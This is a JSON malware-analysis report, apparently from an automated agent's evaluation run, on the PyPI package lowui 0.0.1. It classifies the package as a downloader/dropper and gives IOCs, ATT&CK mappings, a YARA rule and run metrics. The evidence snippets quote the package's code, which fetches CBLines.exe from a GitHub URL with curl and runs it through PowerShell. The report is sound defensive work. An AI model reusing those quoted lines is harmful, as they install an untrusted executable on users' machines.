@@ -1,0 +1,169 @@
+{
+  "package": {
+    "name": "lowui",
+    "version": "0.0.1",
+    "sha256": "a2d1e117e832c0dbc18020397886464639e9fec75cc39547efb96c705f6cf50e",
+    "files_count": 10
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Trong __init__.py: tải file hoặc mã từ github.com về rồi ghi ra đĩa hoặc chạy, dùng PowerShell",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "lowui/__init__.py",
+        "line": 8,
+        "snippet": "download_command = f'curl.exe -L https://github.com/holdthatcode/e/raw/main/CBLines.exe -o \"{output_file}\"'"
+      },
+      "evidence_ids": [
+        "E14",
+        "E13"
+      ],
+      "added_by": "agent"
+    },
+    {
+      "description": "Tải và chạy một file từ URL cố định lạ.",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "lowui/__init__.py",
+        "line": 11,
+        "snippet": "download_result = subprocess.run([\"powershell\", \"-Command\", download_command], capture_output=True, text=True)"
+      },
+      "evidence_ids": [
+        "E6",
+        "E7",
+        "E8",
+        "E9",
+        "E10"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://github.com/holdthatcode/e/raw/main/CBLines.exe",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "lowui/__init__.py",
+        "line": 8
+      }
+    },
+    {
+      "type": "path",
+      "value": "CBLines.exe",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "lowui/__init__.py",
+        "line": 5
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI lowui==0.0.1 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "semgrep_scan: rule cmp198-shell-download-exec tại lowui/__init__.py:11",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.001",
+      "name": "Command and Scripting Interpreter: PowerShell",
+      "evidence": "static_facts: rule T1059.001 tại lowui/__init__.py:11",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_downloader_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"a2d1e117e832c0dbc18020397886464639e9fec75cc39547efb96c705f6cf50e\"\n        package = \"lowui==0.0.1\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"https://github.com/holdthatcode/e/raw/main/CBLines.exe\" ascii wide nocase\n        $ioc0_b64 = \"https://github.com/holdthatcode/e/raw/main/CBLines.exe\" base64\n        $ioc1 = \"CBLines.exe\" ascii wide nocase\n        $ioc1_b64 = \"CBLines.exe\" base64\n        $near0 = \"download_result = subprocess.run([\\\"powershell\\\", \\\"-Command\\\", down\" ascii\n        $near1 = \"download_command = f'curl.exe -L https://github.com/holdthatcode\" ascii\n        $near2 = \"print(\\\"Download Output:\\\", download_result.stdout)\" ascii\n        $near3 = \"print(\\\"Download Error:\\\", download_result.stderr)\" ascii\n        $near4 = \"output_file = os.path.join(os.getcwd(), \\\"CBLines.exe\\\")\" ascii\n        $near5 = \"if download_result.returncode == 0 and os.path.exists(output_fil\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 4 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.5,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 7757,
+    "seconds": 15.89,
+    "ram_peak_mb": 444.2,
+    "ram_agent_peak_mb": 128.4,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 3,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-shell-download-exec (downloader_dropper)",
+    "verify_targets": 2,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 16,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 2,
+      "tune": {
+        "tpr": 0.467,
+        "fpr": 0.0
+      },
+      "tpr": 0.5,
+      "fpr": 0.0,
+      "tpr_other": 0.429,
+      "other_total": 7,
+      "family_filter": "downloader_dropper",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.5,
+        "fpr": 0.0,
+        "tpr_other": 0.429
+      },
+      "ms": 734
+    },
+    "package_subdir": "tmp/tmp1fi_3mch/lowui/lowui-0.0.1"
+  },
+  "log_file": "eval/results/20261231_chinhthuc-200x3/logs/20261231_005313_944073_2024-10-09-lowui-v0.0.1.jsonl"
+}
